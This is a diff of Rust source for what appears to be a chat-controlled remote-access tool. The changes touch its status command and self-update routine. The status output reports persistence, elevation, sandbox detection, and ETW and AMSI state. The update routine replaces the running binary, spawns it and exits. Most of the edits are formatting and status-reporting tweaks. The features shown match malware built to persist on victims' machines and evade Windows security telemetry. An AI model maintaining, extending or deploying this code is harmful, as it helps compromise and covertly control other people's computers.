@@ -19,7 +19,8 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
     match name {
         "status" => {
             let s = ctx.st.lock().unwrap();
-            let up = now().saturating_sub(s.get("boot").and_then(|v| v.parse().ok()).unwrap_or(now()));
+            let up =
+                now().saturating_sub(s.get("boot").and_then(|v| v.parse().ok()).unwrap_or(now()));
             out.text = format!(
                 "`{}` @ `{}` · pid {} · up {}s · v{} · auth {} · persist {} · chan `{}`/{} · allow `{}`",
                 cmd::user_name(),
@@ -27,12 +28,21 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 std::process::id(),
                 up,
                 VERSION,
-                ctx.client.auth_status(),
-                if os::persist::target().exists() { "ok" } else { "fail" },
+                s.get("auth").unwrap_or_else(|| {
+                    let a = ctx.client.auth_status();
+                    if a == 0 { "0".into() } else { a.to_string() }
+                }),
+                s.get("persist").unwrap_or_else(|| "?".into()),
                 s.get("chan").unwrap_or_default(),
                 s.get("chan_how").unwrap_or_default(),
                 s.get("allow").unwrap_or_else(|| "all".into())
             );
+            if s.get("guild_err").is_some() {
+                out.text.push_str(" · guild:invalid");
+            }
+            if s.get("token_err").is_some() {
+                out.text.push_str(" · token:placeholder");
+            }
             out.text.push_str(&format!(
                 " · elev:{} · sandbox:{} · mode:{} · etw:{} · amsi:{} · sc:{}",
                 u8::from(is_elevated()),
@@ -179,7 +189,11 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             let mut s = ctx.st.lock().unwrap();
             let cur = s.get("allow").unwrap_or_default();
             if arg.is_empty() || arg == "list" {
-                out.text = if cur.is_empty() { "all users".into() } else { cur };
+                out.text = if cur.is_empty() {
+                    "all users".into()
+                } else {
+                    cur
+                };
             } else if arg == "clear" {
                 s.del("allow");
                 out.text = "allowlist cleared".into();
@@ -315,8 +329,10 @@ fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
     out.text = format!("updated ({} bytes)", b.len());
     let c = ctx.chan.lock().unwrap().clone();
     let _ = ctx.client.send_text(&c, &out.text);
-    let _ = std::process::Command::new(&target).arg("--wait").arg("--now").spawn();
+    let _ = std::process::Command::new(&target)
+        .arg("--wait")
+        .arg("--now")
+        .spawn();
     std::thread::sleep(Duration::from_millis(500));
     std::process::exit(0);
 }
-
